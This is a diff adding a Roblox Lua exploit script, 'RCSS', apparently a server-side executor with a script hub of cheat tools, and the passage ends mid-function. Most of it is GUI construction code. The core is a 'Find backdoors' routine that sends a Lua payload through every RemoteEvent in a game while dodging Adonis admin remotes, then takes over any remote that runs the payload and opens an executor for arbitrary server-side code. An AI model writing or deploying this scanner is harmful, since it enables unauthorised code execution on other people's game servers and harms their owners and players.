@@ -1,0 +1,804 @@
+
+--Simple protection mechanism
+local LP = game:GetService("Players").LocalPlayer
+
+--if not LP:IsInGroup(3396710) then
+--	game:GetService("Players").LocalPlayer:Kick("You are not whitelisted")
+--end
+
+
+
+-- Objects
+
+-- Gui to Lua
+-- Version: 3.2
+
+-- Instances:
+
+local RCSS = Instance.new("ScreenGui")
+local DraggableFrameMainFrame = Instance.new("Frame")
+local MainWindow = Instance.new("Frame")
+local LogoPart1 = Instance.new("TextLabel")
+local LogoPart2 = Instance.new("TextLabel")
+local MainFrame = Instance.new("Frame")
+local UIGradient = Instance.new("UIGradient")
+local EXECUTORWINDOWBUTTON = Instance.new("TextButton")
+local UICorner = Instance.new("UICorner")
+local ExecutorFrame = Instance.new("Frame")
+local ExecutorScrollingFrame = Instance.new("ScrollingFrame")
+local ExecutorTextBox = Instance.new("TextBox")
+local ExecuteButton = Instance.new("ImageButton")
+local Respawn = Instance.new("TextButton")
+local R6 = Instance.new("TextButton")
+local SCRIPTHUBWINDOWBUTTON = Instance.new("TextButton")
+local UICorner_2 = Instance.new("UICorner")
+local OTHERWINDOWBUTTON = Instance.new("TextButton")
+local UICorner_3 = Instance.new("UICorner")
+local ScripthubFrame = Instance.new("Frame")
+local ScripthubScrollingFrame = Instance.new("ScrollingFrame")
+local PikaX = Instance.new("TextButton")
+local UICorner_4 = Instance.new("UICorner")
+local WaifuBunny = Instance.new("TextButton")
+local UICorner_5 = Instance.new("UICorner")
+local Etherealhub = Instance.new("TextButton")
+local UICorner_6 = Instance.new("UICorner")
+local KasperUTG = Instance.new("TextButton")
+local UICorner_7 = Instance.new("UICorner")
+local LightningcannonUTG = Instance.new("TextButton")
+local UICorner_8 = Instance.new("UICorner")
+local Retrohub = Instance.new("TextButton")
+local UICorner_9 = Instance.new("UICorner")
+local Johndoehub = Instance.new("TextButton")
+local UICorner_10 = Instance.new("UICorner")
+local Cobraxhub = Instance.new("TextButton")
+local UICorner_11 = Instance.new("UICorner")
+local Aftelinehub = Instance.new("TextButton")
+local UICorner_12 = Instance.new("UICorner")
+local Last = Instance.new("TextLabel")
+local Rainbowhubreborn = Instance.new("TextButton")
+local UICorner_13 = Instance.new("UICorner")
+local OthersFrame = Instance.new("Frame")
+local Credits1 = Instance.new("TextLabel")
+local Credits2 = Instance.new("TextLabel")
+local Version = Instance.new("TextLabel")
+local CloseButton = Instance.new("ImageButton")
+local AttachWindowDraggableFrame = Instance.new("Frame")
+local AttachWindow = Instance.new("Frame")
+local UIGradient_2 = Instance.new("UIGradient")
+local LogoPart1_2 = Instance.new("TextLabel")
+local LogoPart2_2 = Instance.new("TextLabel")
+local TextLabel = Instance.new("TextLabel")
+local Scanner = Instance.new("TextButton")
+
+--Properties:
+
+RCSS.Name = "RCSS"
+RCSS.Parent = game:GetService("CoreGui")
+
+DraggableFrameMainFrame.Name = "DraggableFrameMainFrame"
+DraggableFrameMainFrame.Parent = RCSS
+DraggableFrameMainFrame.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+DraggableFrameMainFrame.Position = UDim2.new(0.112277023, 0, 0.162100449, 0)
+DraggableFrameMainFrame.Size = UDim2.new(0, 263, 0, 30)
+DraggableFrameMainFrame.Visible = false
+DraggableFrameMainFrame.Selectable = true
+
+MainWindow.Name = "MainWindow"
+MainWindow.Parent = DraggableFrameMainFrame
+MainWindow.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+MainWindow.Position = UDim2.new(-0.000754088163, 0, -0.0196347237, 0)
+MainWindow.Size = UDim2.new(0, 263, 0, 309)
+
+LogoPart1.Name = "LogoPart1"
+LogoPart1.Parent = MainWindow
+LogoPart1.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+LogoPart1.BackgroundTransparency = 1.000
+LogoPart1.Position = UDim2.new(-0.106463879, 0, -0.0194174759, 0)
+LogoPart1.Size = UDim2.new(0, 79, 0, 36)
+LogoPart1.Font = Enum.Font.Gotham
+LogoPart1.Text = "R"
+LogoPart1.TextColor3 = Color3.fromRGB(81, 175, 176)
+LogoPart1.TextSize = 14.000
+
+LogoPart2.Name = "LogoPart2"
+LogoPart2.Parent = MainWindow
+LogoPart2.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+LogoPart2.BackgroundTransparency = 1.000
+LogoPart2.Position = UDim2.new(-0.107406847, 0, 0, 0)
+LogoPart2.Size = UDim2.new(0, 105, 0, 36)
+LogoPart2.Font = Enum.Font.Gotham
+LogoPart2.Text = "CSS"
+LogoPart2.TextColor3 = Color3.fromRGB(81, 175, 176)
+LogoPart2.TextSize = 10.000
+
+MainFrame.Name = "MainFrame"
+MainFrame.Parent = MainWindow
+MainFrame.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+MainFrame.BorderColor3 = Color3.fromRGB(53, 53, 53)
+MainFrame.BorderSizePixel = 0
+MainFrame.Position = UDim2.new(0, 0, 0.0970873758, 0)
+MainFrame.Size = UDim2.new(0, 263, 0, 279)
+
+UIGradient.Color = ColorSequence.new{ColorSequenceKeypoint.new(0.00, Color3.fromRGB(255, 255, 255)), ColorSequenceKeypoint.new(0.09, Color3.fromRGB(255, 255, 255)), ColorSequenceKeypoint.new(1.00, Color3.fromRGB(86, 0, 210))}
+UIGradient.Rotation = 90
+UIGradient.Parent = MainFrame
+
+EXECUTORWINDOWBUTTON.Name = "EXECUTORWINDOWBUTTON"
+EXECUTORWINDOWBUTTON.Parent = MainFrame
+EXECUTORWINDOWBUTTON.BackgroundColor3 = Color3.fromRGB(87, 0, 210)
+EXECUTORWINDOWBUTTON.BackgroundTransparency = 0.750
+EXECUTORWINDOWBUTTON.BorderSizePixel = 0
+EXECUTORWINDOWBUTTON.Position = UDim2.new(0.0380228125, 0, 0.0215053763, 0)
+EXECUTORWINDOWBUTTON.Size = UDim2.new(0, 76, 0, 23)
+EXECUTORWINDOWBUTTON.Font = Enum.Font.SourceSans
+EXECUTORWINDOWBUTTON.Text = "Executor"
+EXECUTORWINDOWBUTTON.TextColor3 = Color3.fromRGB(0, 0, 0)
+EXECUTORWINDOWBUTTON.TextSize = 14.000
+
+UICorner.Parent = EXECUTORWINDOWBUTTON
+
+ExecutorFrame.Name = "ExecutorFrame"
+ExecutorFrame.Parent = MainFrame
+ExecutorFrame.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ExecutorFrame.BackgroundTransparency = 1.000
+ExecutorFrame.Position = UDim2.new(0, 0, 0.125448033, 0)
+ExecutorFrame.Size = UDim2.new(0, 262, 0, 244)
+
+ExecutorScrollingFrame.Name = "ExecutorScrollingFrame"
+ExecutorScrollingFrame.Parent = ExecutorFrame
+ExecutorScrollingFrame.Active = true
+ExecutorScrollingFrame.BackgroundColor3 = Color3.fromRGB(144, 144, 144)
+ExecutorScrollingFrame.BackgroundTransparency = 1.000
+ExecutorScrollingFrame.BorderSizePixel = 0
+ExecutorScrollingFrame.Position = UDim2.new(0.0381679386, 0, 0, 0)
+ExecutorScrollingFrame.Size = UDim2.new(0, 203, 0, 234)
+ExecutorScrollingFrame.ScrollBarThickness = 7
+
+ExecutorTextBox.Name = "ExecutorTextBox"
+ExecutorTextBox.Parent = ExecutorScrollingFrame
+ExecutorTextBox.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ExecutorTextBox.Size = UDim2.new(0, 203, 0, 487)
+ExecutorTextBox.ClearTextOnFocus = false
+ExecutorTextBox.Font = Enum.Font.Code
+ExecutorTextBox.MultiLine = true
+ExecutorTextBox.Text = ""
+ExecutorTextBox.TextColor3 = Color3.fromRGB(0, 0, 0)
+ExecutorTextBox.TextSize = 13.000
+ExecutorTextBox.TextWrapped = true
+ExecutorTextBox.TextXAlignment = Enum.TextXAlignment.Left
+ExecutorTextBox.TextYAlignment = Enum.TextYAlignment.Top
+
+ExecuteButton.Name = "ExecuteButton"
+ExecuteButton.Parent = ExecutorFrame
+ExecuteButton.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+ExecuteButton.BackgroundTransparency = 0.600
+ExecuteButton.BorderSizePixel = 0
+ExecuteButton.Position = UDim2.new(0.832061112, 0, 0.80737704, 0)
+ExecuteButton.Size = UDim2.new(0, 35, 0, 33)
+ExecuteButton.Image = "rbxassetid://6764432408"
+ExecuteButton.ImageColor3 = Color3.fromRGB(81, 175, 176)
+ExecuteButton.ImageRectOffset = Vector2.new(100, 150)
+ExecuteButton.ImageRectSize = Vector2.new(50, 50)
+
+Respawn.Name = "Respawn"
+Respawn.Parent = ExecutorFrame
+Respawn.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+Respawn.BackgroundTransparency = 0.600
+Respawn.BorderSizePixel = 0
+Respawn.Position = UDim2.new(0.831900775, 0, 0.651901662, 0)
+Respawn.Size = UDim2.new(0, 35, 0, 33)
+Respawn.Font = Enum.Font.SourceSans
+Respawn.Text = "RE"
+Respawn.TextColor3 = Color3.fromRGB(81, 175, 176)
+Respawn.TextSize = 25.000
+
+R6.Name = "R6"
+R6.Parent = ExecutorFrame
+R6.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+R6.BackgroundTransparency = 0.600
+R6.BorderSizePixel = 0
+R6.Position = UDim2.new(0.831900775, 0, 0.495901644, 0)
+R6.Size = UDim2.new(0, 35, 0, 33)
+R6.Font = Enum.Font.SourceSans
+R6.Text = "R6"
+R6.TextColor3 = Color3.fromRGB(81, 175, 176)
+R6.TextSize = 25.000
+
+SCRIPTHUBWINDOWBUTTON.Name = "SCRIPTHUBWINDOWBUTTON"
+SCRIPTHUBWINDOWBUTTON.Parent = MainFrame
+SCRIPTHUBWINDOWBUTTON.BackgroundColor3 = Color3.fromRGB(87, 0, 210)
+SCRIPTHUBWINDOWBUTTON.BackgroundTransparency = 0.750
+SCRIPTHUBWINDOWBUTTON.BorderSizePixel = 0
+SCRIPTHUBWINDOWBUTTON.Position = UDim2.new(0.353612185, 0, 0.0215053763, 0)
+SCRIPTHUBWINDOWBUTTON.Size = UDim2.new(0, 76, 0, 23)
+SCRIPTHUBWINDOWBUTTON.Font = Enum.Font.SourceSans
+SCRIPTHUBWINDOWBUTTON.Text = "Script hub"
+SCRIPTHUBWINDOWBUTTON.TextColor3 = Color3.fromRGB(0, 0, 0)
+SCRIPTHUBWINDOWBUTTON.TextSize = 14.000
+
+UICorner_2.Parent = SCRIPTHUBWINDOWBUTTON
+
+OTHERWINDOWBUTTON.Name = "OTHERWINDOWBUTTON"
+OTHERWINDOWBUTTON.Parent = MainFrame
+OTHERWINDOWBUTTON.BackgroundColor3 = Color3.fromRGB(87, 0, 210)
+OTHERWINDOWBUTTON.BackgroundTransparency = 0.750
+OTHERWINDOWBUTTON.BorderSizePixel = 0
+OTHERWINDOWBUTTON.Position = UDim2.new(0.673003852, 0, 0.0215053763, 0)
+OTHERWINDOWBUTTON.Size = UDim2.new(0, 76, 0, 23)
+OTHERWINDOWBUTTON.Font = Enum.Font.SourceSans
+OTHERWINDOWBUTTON.Text = "Info"
+OTHERWINDOWBUTTON.TextColor3 = Color3.fromRGB(0, 0, 0)
+OTHERWINDOWBUTTON.TextSize = 14.000
+
+UICorner_3.Parent = OTHERWINDOWBUTTON
+
+ScripthubFrame.Name = "ScripthubFrame"
+ScripthubFrame.Parent = MainFrame
+ScripthubFrame.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ScripthubFrame.BackgroundTransparency = 1.000
+ScripthubFrame.Position = UDim2.new(0, 0, 0.125448033, 0)
+ScripthubFrame.Size = UDim2.new(0, 262, 0, 244)
+ScripthubFrame.Visible = false
+
+ScripthubScrollingFrame.Name = "ScripthubScrollingFrame"
+ScripthubScrollingFrame.Parent = ScripthubFrame
+ScripthubScrollingFrame.Active = true
+ScripthubScrollingFrame.BackgroundColor3 = Color3.fromRGB(144, 144, 144)
+ScripthubScrollingFrame.BackgroundTransparency = 1.000
+ScripthubScrollingFrame.BorderSizePixel = 0
+ScripthubScrollingFrame.Position = UDim2.new(0.0381679386, 0, 0, 0)
+ScripthubScrollingFrame.Size = UDim2.new(0, 243, 0, 234)
+ScripthubScrollingFrame.ScrollBarThickness = 7
+
+PikaX.Name = "PikaX"
+PikaX.Parent = ScripthubScrollingFrame
+PikaX.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+PikaX.BackgroundTransparency = 0.500
+PikaX.Position = UDim2.new(0.0120000001, 0, 0.0799999982, 0)
+PikaX.Size = UDim2.new(0, 224, 0, 22)
+PikaX.Font = Enum.Font.SourceSans
+PikaX.Text = "PikaX hub"
+PikaX.TextColor3 = Color3.fromRGB(0, 0, 0)
+PikaX.TextSize = 14.000
+
+UICorner_4.Parent = PikaX
+
+WaifuBunny.Name = "WaifuBunny"
+WaifuBunny.Parent = ScripthubScrollingFrame
+WaifuBunny.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+WaifuBunny.BackgroundTransparency = 0.500
+WaifuBunny.Position = UDim2.new(0.0123456791, 0, 0.0159523226, 0)
+WaifuBunny.Size = UDim2.new(0, 224, 0, 22)
+WaifuBunny.Font = Enum.Font.SourceSans
+WaifuBunny.Text = "Waifu bunny"
+WaifuBunny.TextColor3 = Color3.fromRGB(0, 0, 0)
+WaifuBunny.TextSize = 14.000
+
+UICorner_5.Parent = WaifuBunny
+
+Etherealhub.Name = "Ethereal hub"
+Etherealhub.Parent = ScripthubScrollingFrame
+Etherealhub.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Etherealhub.BackgroundTransparency = 0.500
+Etherealhub.Position = UDim2.new(0.0120000001, 0, 0.467999995, 0)
+Etherealhub.Size = UDim2.new(0, 224, 0, 22)
+Etherealhub.Font = Enum.Font.SourceSans
+Etherealhub.Text = "Ethereal hub"
+Etherealhub.TextColor3 = Color3.fromRGB(0, 0, 0)
+Etherealhub.TextSize = 14.000
+
+UICorner_6.Parent = Etherealhub
+
+KasperUTG.Name = "Kasper UTG"
+KasperUTG.Parent = ScripthubScrollingFrame
+KasperUTG.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+KasperUTG.BackgroundTransparency = 0.500
+KasperUTG.Position = UDim2.new(0.0120000001, 0, 0.338, 0)
+KasperUTG.Size = UDim2.new(0, 224, 0, 22)
+KasperUTG.Font = Enum.Font.SourceSans
+KasperUTG.Text = "Kasper UTG"
+KasperUTG.TextColor3 = Color3.fromRGB(0, 0, 0)
+KasperUTG.TextSize = 14.000
+
+UICorner_7.Parent = KasperUTG
+
+LightningcannonUTG.Name = "Lightning cannon UTG"
+LightningcannonUTG.Parent = ScripthubScrollingFrame
+LightningcannonUTG.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+LightningcannonUTG.BackgroundTransparency = 0.500
+LightningcannonUTG.Position = UDim2.new(0.0120000001, 0, 0.273000002, 0)
+LightningcannonUTG.Size = UDim2.new(0, 224, 0, 22)
+LightningcannonUTG.Font = Enum.Font.SourceSans
+LightningcannonUTG.Text = "Lightning cannon UTG"
+LightningcannonUTG.TextColor3 = Color3.fromRGB(0, 0, 0)
+LightningcannonUTG.TextSize = 14.000
+
+UICorner_8.Parent = LightningcannonUTG
+
+Retrohub.Name = "Retro hub"
+Retrohub.Parent = ScripthubScrollingFrame
+Retrohub.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Retrohub.BackgroundTransparency = 0.500
+Retrohub.Position = UDim2.new(0.0120000001, 0, 0.402999997, 0)
+Retrohub.Size = UDim2.new(0, 224, 0, 22)
+Retrohub.Font = Enum.Font.SourceSans
+Retrohub.Text = "Retro hub"
+Retrohub.TextColor3 = Color3.fromRGB(0, 0, 0)
+Retrohub.TextSize = 14.000
+
+UICorner_9.Parent = Retrohub
+
+Johndoehub.Name = "John doe hub"
+Johndoehub.Parent = ScripthubScrollingFrame
+Johndoehub.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Johndoehub.BackgroundTransparency = 0.500
+Johndoehub.Position = UDim2.new(0.0120000001, 0, 0.209999993, 0)
+Johndoehub.Size = UDim2.new(0, 224, 0, 22)
+Johndoehub.Font = Enum.Font.SourceSans
+Johndoehub.Text = "John doe hub"
+Johndoehub.TextColor3 = Color3.fromRGB(0, 0, 0)
+Johndoehub.TextSize = 14.000
+
+UICorner_10.Parent = Johndoehub
+
+Cobraxhub.Name = "Cobra x hub"
+Cobraxhub.Parent = ScripthubScrollingFrame
+Cobraxhub.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Cobraxhub.BackgroundTransparency = 0.500
+Cobraxhub.Position = UDim2.new(0.0120000001, 0, 0.532999992, 0)
+Cobraxhub.Size = UDim2.new(0, 224, 0, 22)
+Cobraxhub.Font = Enum.Font.SourceSans
+Cobraxhub.Text = "Cobra X hub"
+Cobraxhub.TextColor3 = Color3.fromRGB(0, 0, 0)
+Cobraxhub.TextSize = 14.000
+
+UICorner_11.Parent = Cobraxhub
+
+Aftelinehub.Name = "Afteline hub"
+Aftelinehub.Parent = ScripthubScrollingFrame
+Aftelinehub.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Aftelinehub.BackgroundTransparency = 0.500
+Aftelinehub.Position = UDim2.new(0.0120000001, 0, 0.144999996, 0)
+Aftelinehub.Size = UDim2.new(0, 224, 0, 22)
+Aftelinehub.Font = Enum.Font.SourceSans
+Aftelinehub.Text = "Afteline hub"
+Aftelinehub.TextColor3 = Color3.fromRGB(0, 0, 0)
+Aftelinehub.TextSize = 14.000
+
+UICorner_12.Parent = Aftelinehub
+
+Last.Name = "Last"
+Last.Parent = ScripthubScrollingFrame
+Last.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Last.BackgroundTransparency = 1.000
+Last.Position = UDim2.new(0.0864197537, 0, 0.629098356, 0)
+Last.Size = UDim2.new(0, 200, 0, 50)
+Last.Font = Enum.Font.SourceSans
+Last.Text = "More coming soon!"
+Last.TextColor3 = Color3.fromRGB(255, 255, 255)
+Last.TextSize = 30.000
+
+Rainbowhubreborn.Name = "Rainbow hub reborn"
+Rainbowhubreborn.Parent = ScripthubScrollingFrame
+Rainbowhubreborn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Rainbowhubreborn.BackgroundTransparency = 0.500
+Rainbowhubreborn.Position = UDim2.new(0.0120000001, 0, 0.597000003, 0)
+Rainbowhubreborn.Size = UDim2.new(0, 224, 0, 22)
+Rainbowhubreborn.Font = Enum.Font.SourceSans
+Rainbowhubreborn.Text = "Rainbow hub reborn"
+Rainbowhubreborn.TextColor3 = Color3.fromRGB(0, 0, 0)
+Rainbowhubreborn.TextSize = 14.000
+
+UICorner_13.Parent = Rainbowhubreborn
+
+OthersFrame.Name = "OthersFrame"
+OthersFrame.Parent = MainFrame
+OthersFrame.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+OthersFrame.BackgroundTransparency = 1.000
+OthersFrame.Position = UDim2.new(0, 0, 0.125448033, 0)
+OthersFrame.Size = UDim2.new(0, 262, 0, 244)
+OthersFrame.Visible = false
+
+Credits1.Name = "Credits#1"
+Credits1.Parent = OthersFrame
+Credits1.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Credits1.BackgroundTransparency = 1.000
+Credits1.BorderColor3 = Color3.fromRGB(27, 42, 53)
+Credits1.Position = UDim2.new(0.11516352, 0, 0.0491803288, 0)
+Credits1.Size = UDim2.new(0, 200, 0, 50)
+Credits1.Font = Enum.Font.SourceSans
+Credits1.Text = "Made by: <b><u>Harkinian</u></b>"
+Credits1.TextColor3 = Color3.fromRGB(0, 0, 0)
+Credits1.TextSize = 20.000
+
+Credits2.Name = "Credits#2"
+Credits2.Parent = OthersFrame
+Credits2.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Credits2.BackgroundTransparency = 1.000
+Credits2.BorderColor3 = Color3.fromRGB(27, 42, 53)
+Credits2.Position = UDim2.new(0.118980311, 0, 0.161885247, 0)
+Credits2.Size = UDim2.new(0, 200, 0, 50)
+Credits2.Font = Enum.Font.SourceSans
+Credits2.Text = "Without help from anybody"
+Credits2.TextColor3 = Color3.fromRGB(0, 0, 0)
+Credits2.TextSize = 20.000
+Credits2.TextWrapped = true
+
+Version.Name = "Version"
+Version.Parent = OthersFrame
+Version.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Version.BackgroundTransparency = 1.000
+Version.Position = UDim2.new(0.118320614, 0, 0.864754081, 0)
+Version.Size = UDim2.new(0, 200, 0, 33)
+Version.Font = Enum.Font.SourceSans
+Version.Text = "V 1.0.0"
+Version.TextColor3 = Color3.fromRGB(0, 0, 0)
+Version.TextSize = 35.000
+
+CloseButton.Name = "CloseButton"
+CloseButton.Parent = MainWindow
+CloseButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+CloseButton.BackgroundTransparency = 1.000
+CloseButton.BorderSizePixel = 0
+CloseButton.Position = UDim2.new(0.902451336, 0, -0.00316116214, 0)
+CloseButton.Size = UDim2.new(0, 25, 0, 25)
+CloseButton.Image = "rbxassetid://3926305904"
+CloseButton.ImageColor3 = Color3.fromRGB(0, 0, 0)
+CloseButton.ImageRectOffset = Vector2.new(284, 4)
+CloseButton.ImageRectSize = Vector2.new(24, 24)
+
+AttachWindowDraggableFrame.Name = "AttachWindowDraggableFrame"
+AttachWindowDraggableFrame.Parent = RCSS
+AttachWindowDraggableFrame.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+AttachWindowDraggableFrame.BackgroundTransparency = 1.000
+AttachWindowDraggableFrame.Position = UDim2.new(0.289611757, 0, 0.182648405, 0)
+AttachWindowDraggableFrame.Size = UDim2.new(0, 233, 0, 39)
+AttachWindowDraggableFrame.Selectable = true
+
+AttachWindow.Name = "AttachWindow"
+AttachWindow.Parent = AttachWindowDraggableFrame
+AttachWindow.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+AttachWindow.Position = UDim2.new(-0.00482685864, 0, -0.00666666031, 0)
+AttachWindow.Size = UDim2.new(0, 235, 0, 239)
+
+UIGradient_2.Color = ColorSequence.new{ColorSequenceKeypoint.new(0.00, Color3.fromRGB(255, 255, 255)), ColorSequenceKeypoint.new(0.09, Color3.fromRGB(255, 255, 255)), ColorSequenceKeypoint.new(1.00, Color3.fromRGB(86, 0, 210))}
+UIGradient_2.Rotation = 90
+UIGradient_2.Parent = AttachWindow
+
+LogoPart1_2.Name = "LogoPart1"
+LogoPart1_2.Parent = AttachWindow
+LogoPart1_2.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+LogoPart1_2.BackgroundTransparency = 1.000
+LogoPart1_2.Position = UDim2.new(-0.106463879, 0, -0.0194174759, 0)
+LogoPart1_2.Size = UDim2.new(0, 79, 0, 36)
+LogoPart1_2.Font = Enum.Font.Gotham
+LogoPart1_2.Text = "R"
+LogoPart1_2.TextColor3 = Color3.fromRGB(81, 175, 176)
+LogoPart1_2.TextSize = 14.000
+
+LogoPart2_2.Name = "LogoPart2"
+LogoPart2_2.Parent = AttachWindow
+LogoPart2_2.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+LogoPart2_2.BackgroundTransparency = 1.000
+LogoPart2_2.Position = UDim2.new(-0.107406847, 0, 0, 0)
+LogoPart2_2.Size = UDim2.new(0, 105, 0, 36)
+LogoPart2_2.Font = Enum.Font.Gotham
+LogoPart2_2.Text = "CSS"
+LogoPart2_2.TextColor3 = Color3.fromRGB(81, 175, 176)
+LogoPart2_2.TextSize = 10.000
+
+TextLabel.Parent = AttachWindow
+TextLabel.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+TextLabel.BackgroundTransparency = 1.000
+TextLabel.Position = UDim2.new(0.0638297945, 0, 0.297071129, 0)
+TextLabel.Size = UDim2.new(0, 205, 0, 50)
+TextLabel.Font = Enum.Font.SourceSans
+TextLabel.Text = "Welcome to RCSS"
+TextLabel.TextColor3 = Color3.fromRGB(0, 0, 0)
+TextLabel.TextSize = 36.000
+
+Scanner.Name = "Scanner"
+Scanner.Parent = AttachWindow
+Scanner.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+Scanner.BackgroundTransparency = 0.600
+Scanner.BorderSizePixel = 0
+Scanner.Position = UDim2.new(0.0723404288, 0, 0.623430967, 0)
+Scanner.Size = UDim2.new(0, 200, 0, 50)
+Scanner.Font = Enum.Font.SourceSans
+Scanner.Text = "Find backdoors"
+Scanner.TextColor3 = Color3.fromRGB(0, 0, 0)
+Scanner.TextSize = 27.000
+
+--Other variables needed
+local RemoteBackdoor = nil
+local Skip = {"016c11657b", "7d565d6904"}
+local Dict = {}
+local AlreadyScanned = false
+local hotkey = Enum.KeyCode.Delete
+local UIS = game:GetService("UserInputService")
+local opened = true
+
+--Scripts beginning
+
+UIS.InputBegan:Connect(function(key)
+	if key.keyCode == hotkey and RemoteBackdoor:IsA("RemoteEvent") then
+		if UIS:GetFocusedTextBox() == nil then
+			if opened == true then
+				DraggableFrameMainFrame.Visible = false
+				DraggableFrameMainFrame.Active = false
+				opened = false
+			elseif opened == false then
+				DraggableFrameMainFrame.Visible = true
+				DraggableFrameMainFrame.Active = true
+				opened = true
+			end
+		end
+	end
+end)
+
+function showHint(title, text)
+	game.StarterGui:SetCore("SendNotification", {
+		Title = title; 
+		Text = text; 
+	})
+end
+
+--Smoothdrag for AttachWindow
+
+
+local UIS2 = game:GetService("UserInputService")
+function dragify(Frame)
+    dragToggle = nil
+    local dragSpeed = 0
+    dragInput = nil
+    dragStart = nil
+    local dragPos = nil
+    function updateInput(input)
+        local Delta = input.Position - dragStart
+        local Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + Delta.X, startPos.Y.Scale, startPos.Y.Offset + Delta.Y)
+        game:GetService("TweenService"):Create(Frame, TweenInfo.new(0.25), {Position = Position}):Play()
+    end
+    Frame.InputBegan:Connect(function(input)
+        if (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) and UIS2:GetFocusedTextBox() == nil then
+            dragToggle = true
+            dragStart = input.Position
+            startPos = Frame.Position
+            input.Changed:Connect(function()
+                if input.UserInputState == Enum.UserInputState.End then
+                    dragToggle = false
+                end
+            end)
+        end
+    end)
+    Frame.InputChanged:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+            dragInput = input
+        end
+    end)
+    game:GetService("UserInputService").InputChanged:Connect(function(input)
+        if input == dragInput and dragToggle then
+            updateInput(input)
+        end
+    end)
+end
+
+function dragify2(Frame)
+    dragToggle = nil
+    local dragSpeed = 0
+    dragInput = nil
+    dragStart = nil
+    local dragPos = nil
+    function updateInput(input)
+        local Delta = input.Position - dragStart
+        local Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + Delta.X, startPos.Y.Scale, startPos.Y.Offset + Delta.Y)
+        game:GetService("TweenService"):Create(Frame, TweenInfo.new(0.25), {Position = Position}):Play()
+    end
+    Frame.InputBegan:Connect(function(input)
+        if (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) and UIS2:GetFocusedTextBox() == nil then
+            dragToggle = true
+            dragStart = input.Position
+            startPos = Frame.Position
+            input.Changed:Connect(function()
+                if input.UserInputState == Enum.UserInputState.End then
+                    dragToggle = false
+                end
+            end)
+        end
+    end)
+    Frame.InputChanged:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+            dragInput = input
+        end
+    end)
+    game:GetService("UserInputService").InputChanged:Connect(function(input)
+        if input == dragInput and dragToggle then
+            updateInput(input)
+        end
+    end)
+end
+
+dragify(AttachWindowDraggableFrame)
+dragify2(DraggableFrameMainFrame)
+
+
+--Scan function
+Scanner.MouseButton1Click:Connect(function()
+	if AlreadyScanned == false then
+		AlreadyScanned = true
+		local GenScript = function(Remote)
+			return [[i=Instance.new("StringValue", workspace) i.Name="333555777YEET" i.Value="]]..tostring(Remote:GetFullName())..[["]]
+		end
+
+
+		local function hasKeyword(s)
+			for _, keyword in ipairs(Skip) do
+				if (s:find(keyword, 1, true)) then
+					return true
+				end
+			end
+			return false
+		end
+		
+		local function AntiAdonis(x)
+		    local ReturnValue = false
+		    if #x:GetChildren() ~= 0 then
+		        for _, v in pairs(x:GetChildren()) do
+		            if string.lower(v.Name) == "__function" then
+		                ReturnValue = true
+		            end
+		        end
+		    end
+		    return ReturnValue
+		end
+	    
+		        
+
+		local CreateFile = function()
+			local Remotes = game:GetDescendants()
+
+			for _,v in pairs(Remotes) do
+				if v:IsA("RemoteEvent") and hasKeyword(v.Name) == false and not AntiAdonis(v) then
+					Dict[tostring(v:GetFullName())] = v
+					v:FireServer(GenScript(v))
+					game:GetService("RunService").Stepped:Wait()
+				end
+			end
+			return true
+		end
+		
+		CheckGood = CreateFile()
+		
+		wait(1.5)
+		
+		local WorkspaceInstance = workspace:GetChildren()
+		
+		for _, v in pairs(WorkspaceInstance) do
+			if v.Name == "333555777YEET" then
+				local NewInstance = Dict[v.Value]
+				v:Destroy()
+				if RemoteBackdoor == nil then
+					RemoteBackdoor = NewInstance
+					AttachWindowDraggableFrame.Visible = false
+					AttachWindowDraggableFrame.Active = false
+					DraggableFrameMainFrame.Visible = true
+					DraggableFrameMainFrame.Visible = true
+				end
+			end
+		end
+		if RemoteBackdoor == nil then
+			wait(1.5)
+			for _, v in pairs(WorkspaceInstance) do
+				if v.Name == "333555777YEET" then
+					local NewInstance = Dict[v.Value]
+					v:Destroy()
+					if RemoteBackdoor == nil then
+						RemoteBackdoor = NewInstance
+						AttachWindowDraggableFrame.Visible = false
+						AttachWindowDraggableFrame.Active = false
+						DraggableFrameMainFrame.Visible = true
+						DraggableFrameMainFrame.Visible = true
+					end
+				end
+			end
+		end
+	end
+	if RemoteBackdoor == nil then
+		showHint("RCSS", "No backdoor found")
+		RCSS:Destroy()
+	else
